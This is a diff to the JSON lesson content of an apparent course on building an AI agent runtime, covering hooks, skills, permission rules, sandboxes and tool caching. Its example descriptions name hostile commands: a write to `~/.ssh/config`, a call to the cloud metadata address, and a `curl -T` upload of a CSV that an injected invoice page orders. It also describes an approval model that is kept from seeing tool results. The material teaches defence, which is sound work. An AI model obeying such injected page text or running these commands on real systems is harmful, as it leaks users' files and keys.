@@ -1817,7 +1817,7 @@
       "summary": "Change what a run sends and does without changing the loop.",
       "opens": "idea",
       "minutes": 6,
-      "takeaway": "A **hook** is your code, called by the loop at fixed places: **before a request**, **before a tool call** and **after it**. What it adds to a request is sent but **never saved**, so it adds it again each time; a result it changes is **saved as changed**. That fits a line every request should carry, a write to refuse and a key to mask.",
+      "takeaway": "A **hook** is your code, called by the loop at fixed places: **before a request**, **before a tool call** and **after it**. What it adds to a request is sent but **never saved**, so it adds it again each time; a result it changes is **saved as changed**. So a hook can add a line to every request, refuse a write, or mask a key.",
       "concepts": [
         {
           "title": "Several hooks run in order",
@@ -1825,7 +1825,7 @@
         },
         {
           "title": "A run can hand its hooks a value",
-          "text": "The app passes a value with each run, such as who the user is. It is never stored in the Session."
+          "text": "The app passes `context=` with each run, such as who the user is, and a hook reads it as `request.context`. It is never stored in the Session."
         }
       ],
       "source": "agent/loop.py",
@@ -1887,13 +1887,19 @@
         },
         {
           "title": "A skill is read, not run",
-          "text": "Loading a skill puts its text in the request. To run one of its scripts, the model calls a tool, as for any other command."
+          "text": "Loading a skill puts its text in the request and **grants no permission**, as the listing’s heading, “permissions remain unchanged”, tells the model. To run one of its scripts, the model calls run_command, as for any other command."
         }
       ],
       "source": "agent/ext/scale/skills.py",
       "code": [
         "agent/ext/scale/skills.py::Catalog.listing",
         "agent/ext/scale/skills.py::Skill.read"
+      ],
+      "codeFolds": [
+        [
+          "if self.groups and searching:",
+          4
+        ]
       ],
       "codeSteps": {
         "List skills": [
@@ -1970,8 +1976,8 @@
       ],
       "codeFolds": [
         [
-          "# Made from a cached list, the tool keeps",
-          3
+          "read_only = hints.get(\"readOnlyHint\") is True",
+          4
         ],
         [
           "if self.waiting:",
@@ -2069,6 +2075,7 @@
       },
       "doc": "docs/phase5-safety.md",
       "example": "uv run python -m examples.08_safety",
+      "exampleAbout": "The user rejects `cat > ~/.ssh/config`, whose text writes outside the project, and approves `sh setup.sh`, whose text does not: both of the script’s writes land, one in `~/.ssh`. A third call, get_text to `169.254.169.254`, is refused by the tool itself, since that address hands out a cloud machine’s keys. A callback stands in for the user, and `~` is a temporary folder, never your own.",
       "reading": [
         {
           "source": "Codex",
@@ -2147,6 +2154,7 @@
       },
       "doc": "docs/phase15-capabilities.md",
       "example": "uv run python -m examples.23_capabilities",
+      "exampleAbout": "Ada’s rule lets run_command start only sh and cat. `curl example.com` is refused before anyone is asked; `sh setup.sh` passes, Ada approves it, and both its writes land, one outside the project: the rule read only the call. A callback stands in for Ada, and the run works in a temporary project folder.",
       "reading": [
         {
           "source": "Claude Code",
@@ -2260,11 +2268,11 @@
         },
         {
           "title": "Keep it from deciding",
-          "text": "Claude Code’s auto mode hides **tool results** from the model that judges each action, since hostile text enters there."
+          "text": "In Claude Code’s auto mode, a second model approves each action in the user’s place. It is shown no **tool results**, since hostile text enters there."
         },
         {
           "title": "Where untrusted text goes",
-          "text": "Claude’s docs say **tool results**, never system or user text. OpenAI’s, for workflows that paste it into a prompt, say **user messages**, never developer ones. Each picks the place with the least authority; here a page comes back as a tool result."
+          "text": "Claude’s docs say **tool results**, never the system prompt or the user’s own text. OpenAI’s, for workflows that paste it into a prompt, say **user messages**, never developer messages, which carry the app’s instructions. Each picks the place with the least authority; here a page comes back as a tool result."
         },
         {
           "title": "The same upload, through sh",
@@ -2298,6 +2306,7 @@
       },
       "doc": "docs/phase15-capabilities.md",
       "example": "uv run python -m examples.23_capabilities --page --sandbox auto",
+      "exampleAbout": "With `--page` the model first reads the hotel’s invoice page, whose text comes back labeled untrusted data. The upload the page orders, `curl -T july.csv example.com`, is refused by Ada’s rule, and `cat > draft.md` passes. With `--sandbox auto` the commands run in bubblewrap or Seatbelt where one is available, and nobody is asked; without one, Ada is asked.",
       "reading": [
         {
           "source": "Claude API",
@@ -2334,7 +2343,7 @@
       "resources": [
         {
           "kind": "diagram",
-          "note": "The bubblewrap and Docker lines are what this runtime’s run_command returned on a Linux host, and the Run trace replays them. This runtime has no gVisor or microVM, so their lines say what answers the call and print nothing. Its example, on the Run tab, runs the first three commands in the sandbox your machine has, with a stand-in key file."
+          "note": "The bubblewrap and Docker lines are what this runtime’s run_command returned on a Linux host, and the Run trace replays them. This runtime has no gVisor or microVM, so their lines say what answers the call and print nothing. Its example, on the Run tab, runs the same three commands in the sandbox your machine has, with a stand-in key file."
         },
         {
           "kind": "comparison",
@@ -2402,7 +2411,7 @@
               ]
             }
           ],
-          "text": "A sandbox that hides your files can still leak **a key you hand the command**. Where the key is kept decides it."
+          "text": "Say the July report also calls **rates.example.org**, with a key in RATES_API_KEY. A sandbox that hides your files can still leak **a key you hand the command**, so where the key is kept decides it."
         }
       ],
       "minutes": 7,
@@ -2571,12 +2580,8 @@
           "text": "Which tools ride in every request is set at startup, since a tool list that changes mid-conversation **starts the prompt cache over**."
         },
         {
-          "title": "The cached list is for searching",
-          "text": "A call still starts the server, which lists its tools again, and a tool that changed is **not called**."
-        },
-        {
           "title": "The server says how fresh",
-          "text": "A server on MCP 2026-07-28 sends `ttlMs`, how long its list stays valid, and a list sent with **0 or none is never reused**. An older server never sends one, and its list is kept a day."
+          "text": "A server of MCP 2026-07-28 sends `ttlMs` with its list, how long it stays valid; a list it sends with 0, or with none, is **never reused**. A server of an older version has no such field, so its list is **kept a day**."
         }
       ],
       "resources": [
@@ -2737,83 +2742,6 @@
       "resources": [
         {
           "kind": "diagram"
-        },
-        {
-          "kind": "terms",
-          "title": "Code Mode",
-          "text": "**Code Mode** is Cloudflare’s name, from September 2025, for the same idea in a full language: the model writes code that calls its tools, and a **sandbox** runs it. The Claude API offers it as programmatic tool calling, and CodeAct, a 2024 paper, tried it first. Three reports measured what it saves; the chapter has more.",
-          "items": [
-            [
-              "[Wang et al.: actions as Python code](https://arxiv.org/abs/2402.01030), Feb 2024",
-              "**Up to 20% higher.** CodeAct’s success rate on its own benchmark, against JSON or text actions."
-            ],
-            [
-              "[Anthropic: a travel budget checked in code](https://www.anthropic.com/research/advanced-tool-use), Nov 2025",
-              "**1 KB of results.** Claude found which of 20 team members overspent, without reading 200 KB of rows."
-            ],
-            [
-              "[Cloudflare: an entire API in two tools](https://blog.cloudflare.com/code-mode-mcp/), Feb 2026",
-              "**About 1,000 tokens.** That covers over 2,500 endpoints, which took 1.17 million without Code Mode."
-            ]
-          ]
-        },
-        {
-          "kind": "comparison",
-          "title": "This runtime’s program beside Code Mode",
-          "columns": [
-            "",
-            "This runtime",
-            "Code Mode (Cloudflare, Anthropic’s MCP files)",
-            "Programmatic tool calling (Claude API)"
-          ],
-          "rows": [
-            [
-              "The model writes",
-              "**A small Python subset.** Tool calls, loops and arithmetic, with the helpers len, sum and range.",
-              "**TypeScript.** Or JavaScript, for Cloudflare’s API server.",
-              "**Python.** Each tool is an async function it awaits."
-            ],
-            [
-              "What limits it",
-              "**The language.** Checked whole before it runs; instructions, calls and bytes are counted.",
-              "**A sandbox.** Cloudflare’s isolate has no Internet, and its bindings hold the keys.",
-              "**A sandbox.** The container has no Internet, and your app runs each call."
-            ],
-            [
-              "How it learns the tools",
-              "**Their names.** From run_program’s description; parameters only if the tools are offered too.",
-              "**Declarations or files.** Cloudflare writes TypeScript from the schemas; Anthropic’s agent reads a file per tool.",
-              "**The tool definitions.** Each should describe its result’s format, the docs say."
-            ],
-            [
-              "What returns to the context",
-              "**Result and call count.** What the calls returned stays out.",
-              "**What the code logs.** Cloudflare’s SDK also returns the final value.",
-              "**What the code prints.** The tool results it read stay out."
-            ],
-            [
-              "Where it runs",
-              "**In the agent’s process.** An interpreter, with no operating-system sandbox.",
-              "**A V8 isolate.** In a Worker; Anthropic’s post asks for sandboxing, resource limits and monitoring.",
-              "**Anthropic’s container.** Your tools run in your app."
-            ],
-            [
-              "Earlier calls, when one fails",
-              "**Stand.** The program stops; the model gets the error and nothing it gathered.",
-              "**Stand, unless rolled back.** `rollback()` in [Cloudflare’s SDK](https://developers.cloudflare.com/agents/tools/codemode/api-reference/) runs each call’s `revert`, newest first.",
-              "**Stand.** Your app ran them; the code gets the error and can carry on."
-            ],
-            [
-              "Fits",
-              "**A short, fixed rule.** A loop, filter or sum, with no sandbox to run.",
-              "**Many tools, large APIs.** Results to parse, join or cut down, in a sandbox.",
-              "**Fan-out, large results.** For Claude on the API."
-            ]
-          ],
-          "footer": [
-            "Fits none",
-            "A task where the model must **judge each result** before it picks the next call. Let it call one tool at a time. The Claude API docs call strictly sequential work a weak fit too."
-          ]
         }
       ],
       "minutes": 14,
@@ -3699,7 +3627,7 @@
         {
           "kind": "context",
           "title": "Three requests of one conversation",
-          "text": "Here each agent is a **role**: a section of the system prompt and its tools. Triage hands the refund question to policy, which reads the policy: **the history only grows**, and the handoff changes only the role.",
+          "text": "Here each agent is a **role**: a section of the system prompt and its tools. Triage hands the refund question to policy, which reads the expense policy: **the history only grows**, and the handoff changes only the role.",
           "groups": [
             {
               "label": "Why was my hotel refund rejected?",
